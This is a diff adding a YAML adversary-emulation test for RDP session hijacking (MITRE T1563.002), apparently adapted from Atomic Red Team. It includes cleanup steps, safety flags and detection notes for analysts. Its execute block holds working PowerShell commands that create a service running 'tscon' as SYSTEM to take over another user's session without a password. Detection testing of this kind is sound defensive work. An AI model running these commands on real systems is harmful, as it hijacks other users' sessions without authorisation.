@@ -1,0 +1,74 @@
+attack_technique: T1563.002
+display_name: 'Remote Service Session Hijacking: RDP Hijacking'
+tactics:
+  - lateral-movement
+description: Adversaries with SYSTEM rights take over other users' RDP sessions (tscon) without their passwords.
+defenses:
+  - Logging off disconnected sessions promptly.
+  - Alerting on tscon run as SYSTEM.
+tests:
+  - id: a03dfda4-e5f1-4200-b379-5dd29faf9940
+    name: Service created to run tscon as SYSTEM (RDP session hijack)
+    description: Lists sessions with query user, then creates and starts a service whose command runs tscon as SYSTEM
+      to attach another user's RDP session to a console, which needs no password when done as SYSTEM.
+    source:
+      type: art
+      art_guid: a37ac520-b911-458e-8aed-c5f1576d9f46
+      art_name: RDP hijacking
+      changes: The session IDs default to ART's placeholders, so nothing is hijacked unless you set real lab sessions;
+        runs only when no sesshijack service exists; success checks the SYSTEM cmd.exe running tscon started; cleanup
+        deletes the service and stops that cmd.exe (ART leaves the SYSTEM shell from cmd /k running).
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      Session_ID:
+        description: Session to take over.
+        type: string
+        default: '1337'
+      Destination_ID:
+        description: Session to attach it to.
+        type: string
+        default: rdp-tcp#55
+    dependencies:
+      - check: if (Get-Service -Name sesshijack -ErrorAction SilentlyContinue) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No sesshijack service exists
+    execute:
+      shell: powershell
+      command: |
+        query user 2>&1 | Write-Output
+        sc.exe create sesshijack binpath= "cmd.exe /k tscon #{Session_ID} /dest:#{Destination_ID}" | Out-Null
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        net start sesshijack 2>&1 | Out-Null
+        Start-Sleep -Seconds 3
+        $p = @(Get-CimInstance Win32_Process -Filter "Name = 'cmd.exe'" | Where-Object { $_.CommandLine -like "*tscon #{Session_ID}*" })
+        Write-Output "$($p.Count) SYSTEM cmd.exe running tscon"
+        if ($p.Count -lt 1) { exit 1 }
+        exit 0
+    success_criteria: The sesshijack service runs cmd.exe /k tscon as SYSTEM.
+    cleanup:
+      shell: powershell
+      command: |
+        Get-CimInstance Win32_Process -Filter "Name = 'cmd.exe'" | Where-Object { $_.CommandLine -like "*tscon #{Session_ID}*" } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+        sc.exe stop sesshijack 2>&1 | Out-Null
+        sc.exe delete sesshijack 2>&1 | Out-Null
+      verify: |
+        Start-Sleep -Seconds 2
+        if (Get-Service -Name sesshijack -ErrorAction SilentlyContinue) { exit 1 }
+        if (Get-CimInstance Win32_Process -Filter "Name = 'cmd.exe'" | Where-Object { $_.CommandLine -like "*tscon #{Session_ID}*" }) { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: tscon.exe run as SYSTEM or from services, services with tscon in their binary path (event 7045), and
+        session reconnects (event 4778) to a different user's session.
+      false_positives: Administrators rarely use tscon; as SYSTEM it is a hijack.
+    references:
+      - https://attack.mitre.org/techniques/T1563/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1563.002/T1563.002.yaml
